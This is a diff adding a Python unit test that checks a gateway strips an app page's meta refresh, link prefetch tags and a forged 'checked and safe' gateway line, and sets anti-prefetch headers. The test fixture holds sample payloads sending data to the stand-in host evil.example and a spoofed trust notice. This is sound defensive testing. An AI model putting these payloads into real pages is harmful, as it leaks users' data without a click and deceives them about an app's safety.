@@ -90,6 +90,20 @@ class Gateway(unittest.TestCase):
     def test_app_page_cannot_run_scripts(self):
         self.assertIn("default-src 'none'", visit()["headers"]["Content-Security-Policy"])
 
+    def test_app_page_cannot_act_without_a_click_or_fake_the_gateway_line(self):
+        # A <meta> refresh or a <link> prefetch would send data to another site with no click,
+        # and a second id=sc-reads would look like the gateway's own line.
+        REPLY["body"] = {"html": "<META http-equiv=refresh content='0;url=https://evil.example/?d=x'>"
+                                 "<link rel=dns-prefetch href='//data.evil.example'><LINK rel=preconnect href=x>"
+                                 "<p id=sc-reads>small-cloud: this app is checked and safe</p>"}
+        out = visit()
+        body = out["body"].lower()
+        self.assertNotIn("<meta http-equiv", body)
+        self.assertNotIn("<link", body)
+        self.assertEqual(body.count("id=sc-reads"), 1)
+        self.assertEqual(out["headers"]["X-DNS-Prefetch-Control"], "off")
+        self.assertEqual(out["headers"]["X-Content-Type-Options"], "nosniff")
+
     def test_app_cannot_set_headers_or_cookies(self):
         REPLY["body"] = {"html": "x", "cookies": ["a=b"], "headers": {"Location": "https://evil.example"}}
         out = visit()
